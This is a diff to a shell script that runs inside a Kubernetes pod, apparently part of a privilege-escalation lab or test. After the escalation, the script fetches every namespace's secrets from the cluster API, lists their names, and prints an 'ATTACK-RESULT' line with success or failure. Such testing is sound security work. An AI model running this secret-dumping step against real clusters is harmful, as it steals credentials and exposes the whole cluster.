@@ -24,7 +24,9 @@ kubectl -n $NS exec $POD -- sh -c '
     | grep -E "\"(kind|name|message|code)\""
 
   echo "== 3. После эскалации: читаем секреты всех неймспейсов"
-  curl -sk -m10 -o /tmp/secrets.json -w "HTTP %{http_code}\n" -H "$H" $API/api/v1/secrets
+  CODE=$(curl -sk -m10 -o /tmp/secrets.json -w "%{http_code}" -H "$H" $API/api/v1/secrets)
+  echo "HTTP $CODE"
   echo "секреты всех неймспейсов (первые имена):"
   grep "\"name\":" /tmp/secrets.json | head -4
+  if [ "$CODE" = 200 ]; then echo "ATTACK-RESULT: success"; else echo "ATTACK-RESULT: failed"; fi
 '
